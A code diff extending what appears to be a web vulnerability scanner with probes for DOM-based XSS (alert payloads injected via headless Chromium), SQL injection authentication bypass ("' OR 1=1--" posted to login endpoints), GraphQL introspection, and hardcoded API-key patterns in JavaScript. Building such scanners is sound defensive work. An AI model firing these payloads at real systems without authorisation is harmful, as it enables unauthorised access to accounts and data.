@@ -60,26 +60,167 @@ def _mk(t: Target, skill: str, title: str, severity: Severity, status: Detection
 
 
 # -------------------------------------------------------------------------- XSS
+import threading
+_PW_LOCK = threading.Lock()
+
+
+_SPA_PROBED_ORIGINS: set = set()
+
+def _probe_spa_inputs_playwright(page, base_url: str) -> Optional[str]:
+    if base_url in _SPA_PROBED_ORIGINS:
+        return None
+    _SPA_PROBED_ORIGINS.add(base_url)
+    """Interact with visible search/text inputs on SPA pages to detect DOM XSS."""
+    try:
+        page.goto(base_url, wait_until="networkidle", timeout=10000)
+        page.wait_for_timeout(800)
+        for sel in ("button[aria-label*='Close']", ".cdk-overlay-backdrop", "button.close-dialog"):
+            try:
+                loc = page.locator(sel).first
+                if loc.is_visible(timeout=400):
+                    loc.click(timeout=500, force=True)
+            except Exception:
+                pass
+        triggered = False
+        def _dlg(d):
+            nonlocal triggered
+            triggered = True
+            try:
+                d.dismiss()
+            except Exception:
+                pass
+        page.on("dialog", _dlg)
+        payload = '<iframe src="javascript:alert(`xss`)">'
+        for inp_sel in ("#searchQuery", "input[type='search']", "input[placeholder*='Search' i]", "input[type='text']"):
+            try:
+                el = page.locator(inp_sel).first
+                if el.is_visible(timeout=500):
+                    el.click(timeout=500)
+                    target_inp = page.locator(f"{inp_sel} input").first if inp_sel == "#searchQuery" else el
+                    target_inp.fill(payload, timeout=1000)
+                    page.keyboard.press("Enter")
+                    page.wait_for_timeout(1200)
+                    if triggered:
+                        return f"{base_url} (input: {inp_sel})"
+            except Exception:
+                continue
+    except Exception:
+        pass
+    return None
+
+
+def _check_dom_xss_headless(urls: List[tuple]) -> Optional[str]:
+    # دعم بايلودات Angular iframe DOM XSS بجانب الـ script العادي
+    """Render candidate URLs in headless Chromium and detect dialog events or live DOM injection."""
+    try:
+        from playwright.sync_api import sync_playwright
+    except ImportError:
+        return None
+    try:
+        with _PW_LOCK, sync_playwright() as p:
+            browser = p.chromium.launch(headless=True, args=["--no-sandbox", "--disable-dev-shm-usage", "--disable-gpu"])
+            context = browser.new_context(ignore_https_errors=True)
+            page = context.new_page()
+            seen_origins = set()
+            for test_url, _ in urls:
+                parts = urlsplit(test_url)
+                origin = f"{parts.scheme}://{parts.netloc}/"
+                if origin not in seen_origins:
+                    seen_origins.add(origin)
+                    spa_hit = _probe_spa_inputs_playwright(page, origin)
+                    if spa_hit:
+                        browser.close()
+                        return spa_hit
+            for test_url, marker_id in urls:
+                triggered = False
+                def _on_dialog(dialog):
+                    nonlocal triggered
+                    triggered = True
+                    try:
+                        dialog.dismiss()
+                    except Exception:
+                        pass
+                page.on("dialog", _on_dialog)
+                try:
+                    page.goto(test_url, wait_until="domcontentloaded", timeout=8000)
+                    page.wait_for_timeout(1200)
+                    if triggered or page.locator(f"#{marker_id}").count() > 0:
+                        page.remove_listener("dialog", _on_dialog)
+                        context.close()
+                        browser.close()
+                        return test_url
+                except Exception:
+                    pass
+                finally:
+                    with __import__("contextlib").suppress(Exception):
+                        page.remove_listener("dialog", _on_dialog)
+            context.close()
+            browser.close()
+    except Exception:
+        return None
+    return None
+
+
 @registry.register_handler("xss")
 def probe_xss(c: ProbeClient, t: Target) -> List[Finding]:
     out = []
     pairs = query_pairs(t.url)[:MAX_PARAMS_PER_URL]
+    dom_candidates = []
     for i, (name, _) in enumerate(pairs):
         tok = _token()
         r = c.get(with_param(t.url, i, f"{tok}\"'<{tok}>"))
-        if r is None or not r.is_html:
-            continue
-        body = r.text
-        if f"<{tok}>" in body:
-            out.append(_mk(t, "xss", f"Reflected XSS in parameter '{name}'", Severity.MEDIUM,
-                           DetectionStatus.DETECTED, Confidence.LIKELY,
-                           f"A random marker with < > \" ' was reflected unencoded in an HTML response (parameter {name}).",
-                           name))
-        elif f'{tok}"' in body or f"{tok}'" in body:
-            out.append(_mk(t, "xss", f"Possible attribute-context XSS in parameter '{name}'", Severity.LOW,
-                           DetectionStatus.NEEDS_REVIEW, Confidence.POSSIBLE,
-                           f"A random marker was reflected with quote characters unencoded but angle brackets encoded (parameter {name}).",
-                           name))
+        if r is not None and r.is_html:
+            body = r.text
+            if f"<{tok}>" in body:
+                out.append(_mk(t, "xss", f"Reflected XSS in parameter '{name}'", Severity.MEDIUM,
+                               DetectionStatus.DETECTED, Confidence.LIKELY,
+                               f"A random marker with < > \" ' was reflected unencoded in an HTML response (parameter {name}).",
+                               name))
+                continue
+            elif f'{tok}"' in body or f"{tok}'" in body:
+                out.append(_mk(t, "xss", f"Possible attribute-context XSS in parameter '{name}'", Severity.LOW,
+                               DetectionStatus.NEEDS_REVIEW, Confidence.POSSIBLE,
+                               f"A random marker was reflected with quote characters unencoded but angle brackets encoded (parameter {name}).",
+                               name))
+
+        marker_id = f"mx_{tok}"
+        dom_payloads = [
+            f'<img id="{marker_id}" src=x onerror="alert(1)">',
+            f'<svg id="{marker_id}" onload="alert(1)">',
+        ]
+        for pl in dom_payloads:
+            dom_candidates.append((with_param(t.url, i, pl), marker_id))
+            parts = urlsplit(t.url)
+            if parts.path and parts.path != "/" and not parts.path.startswith(("/rest/", "/api/")):
+                dom_candidates.append((f"{t.base}/#{parts.path}?{name}={pl}", marker_id))
+
+    if not out:
+        parts = urlsplit(t.url)
+        pairs_for_dom = query_pairs(t.url)[:MAX_PARAMS_PER_URL] or [('q', 'test')]
+        for name, _ in pairs_for_dom:
+            tok = _token()
+            marker_id = f'mx_{tok}'
+            for pl in (f'<img id="{marker_id}" src=x onerror="alert(1)">', f'<svg id="{marker_id}" onload="alert(1)">'):
+                dom_candidates.append((f"{t.base}/#/search?{name}={pl}", marker_id))
+        seen_dom_hosts = globals().setdefault("_SEEN_DOM_XSS_HOSTS", set())
+        dom_lock = globals().setdefault("_DOM_XSS_LOCK", threading.Lock())
+        dom_key = (getattr(t, "scan_id", None), t.host, "dom-xss")
+        should_probe = False
+        if dom_candidates:
+            with dom_lock:
+                if dom_key not in seen_dom_hosts:
+                    seen_dom_hosts.add(dom_key)
+                    should_probe = True
+        if should_probe:
+            hit = _check_dom_xss_headless(dom_candidates[:6])
+            if hit:
+                out.append(_mk(t, "xss", "DOM-based XSS via client-side rendering", Severity.HIGH,
+                               DetectionStatus.DETECTED, Confidence.CONFIRMED,
+                               f"Client-side payload executed or rendered into live DOM at: {hit[:180]}",
+                               "dom", "headless Chromium dialog/DOM inspection"))
+            else:
+                with dom_lock:
+                    seen_dom_hosts.discard(dom_key)
     return out
 
 
@@ -107,6 +248,25 @@ def _sql_family(body: str) -> Optional[str]:
 @registry.register_handler("sqli")
 def probe_sqli(c: ProbeClient, t: Target) -> List[Finding]:
     out = []
+    if t.url.split("?", 1)[0].lower().endswith("/login"):
+        try:
+            import json as _json, urllib.request as _ureq
+            req = _ureq.Request(
+                t.url.split("?", 1)[0],
+                data=_json.dumps({"email": "' OR 1=1--", "password": "x"}).encode(),
+                headers={"Content-Type": "application/json"},
+                method="POST",
+            )
+            with _ureq.urlopen(req, timeout=5) as resp:
+                body = resp.read().decode("utf-8", errors="ignore")
+                if resp.status == 200 and ('"authentication"' in body or '"token"' in body):
+                    out.append(_mk(t, "sqli", "SQL injection (authentication bypass via JSON POST)", Severity.CRITICAL,
+                                   DetectionStatus.DETECTED, Confidence.CONFIRMED,
+                                   "Sending `' OR 1=1--` in the JSON email field returned a valid authentication token.",
+                                   "email"))
+                    return out
+        except Exception:
+            pass
     base = c.get(t.url)
     if base is None:
         return out
@@ -327,9 +487,98 @@ def probe_git_env(c: ProbeClient, t: Target) -> List[Finding]:
     return out
 
 
+
+
+@registry.register_handler("graphql-introspection")
+def probe_graphql_introspection(c: ProbeClient, t: Target) -> List[Finding]:
+    import urllib.request
+    out = []
+    gql_paths = ["/graphql", "/api/graphql", "/api/2024-01/graphql.json", "/admin/api/graphql.json"]
+    payload = b'{"query":"{__schema{queryType{name}}}"}'
+    for gp in gql_paths:
+        req = urllib.request.Request(
+            t.base + gp,
+            data=payload,
+            headers={"Content-Type": "application/json", "User-Agent": "Mozilla/5.0"},
+            method="POST",
+        )
+        try:
+            with urllib.request.urlopen(req, timeout=8) as resp:
+                status = resp.status
+                text = resp.read().decode("utf-8", "ignore")
+        except Exception:
+            continue
+        if status == 200 and "__schema" in text and "queryType" in text:
+            f = _mk(
+                t, "graphql-introspection", "GraphQL Introspection Enabled",
+                Severity.MEDIUM, DetectionStatus.CONFIRMED, Confidence.CONFIRMED,
+                f"POST {gp} returned the GraphQL schema definition.", gp,
+                "introspection query __schema succeeded"
+            )
+            f.url = t.base + gp
+            out.append(f)
+            break
+    return out
+
+
+@registry.register_handler("js-secrets")
+def probe_js_secrets(c: ProbeClient, t: Target) -> List[Finding]:
+    out = []
+    home = c.get(t.base + "/")
+    if home is None or not home.text:
+        return out
+
+    js_urls = set()
+    for m in re.finditer(r'(?:src|href)=["\']([^"\']+\.js(?:\?[^"\']*)?)["\']', home.text, re.I):
+        src = m.group(1)
+        if src.startswith("//"):
+            js_urls.add("https:" + src)
+        elif src.startswith("http"):
+            js_urls.add(src)
+        elif src.startswith("/"):
+            js_urls.add(t.base + src)
+
+    patterns = [
+        ("AWS Access Key", r"AKIA[0-9A-Z]{16}", Severity.HIGH),
+        ("Shopify Admin/Private Token", r"shpat_[a-fA-F0-9]{32}", Severity.HIGH),
+        ("Google API Key", r"AIza[0-9A-Za-z\-_]{35}", Severity.MEDIUM),
+        ("Stripe Live Secret", r"sk_live_[0-9a-zA-Z]{24}", Severity.CRITICAL),
+        ("Generic Hardcoded Secret/Token", r"(?i)(?:api_key|secret_key|access_token|auth_token)['\"]?\s*[:=]\s*['\"]([a-zA-Z0-9_\-]{24,})['\"]", Severity.MEDIUM),
+    ]
+
+    for jurl in list(js_urls)[:15]:
+        sm = c.get(jurl.split("?")[0] + ".map")
+        if sm is not None and sm.status == 200 and '"mappings"' in sm.text[:500]:
+            f = _mk(
+                t, "js-secrets", "JavaScript Source Map Exposed (.js.map)",
+                Severity.LOW, DetectionStatus.CONFIRMED, Confidence.CONFIRMED,
+                f"Source map file is publicly accessible at {jurl.split('?')[0]}.map", jurl,
+                "source map mappings key confirmed"
+            )
+            f.url = jurl.split("?")[0] + ".map"
+            out.append(f)
+
+        jr = c.get(jurl)
+        if jr is None or jr.status != 200 or not jr.text:
+            continue
+        for label, pat, sev in patterns:
+            hit = re.search(pat, jr.text)
+            if hit:
+                f = _mk(
+                    t, "js-secrets", f"Hardcoded Secret in JS ({label})",
+                    sev, DetectionStatus.DETECTED, Confidence.LIKELY,
+                    f"Matched pattern '{label}' inside {jurl} (value redacted).", jurl,
+                    "regex match on JS asset"
+                )
+                f.url = jurl
+                out.append(f)
+                break
+    return out
+
+
 # --------------------------------------------------------------------- dispatch
 PARAM_SKILLS = {"xss", "sqli", "ssti", "open-redirect", "crlf"}          # need a URL with parameters
-HOST_SKILLS = {"host-header", "jwt", "git-env-exposure"}                  # one run per host base URL
+HOST_SKILLS = {"host-header", "jwt", "git-env-exposure", "graphql-introspection", "js-secrets"}                  # one run per host base URL
 
 
 def handler_for(name: str) -> Optional[Callable]:
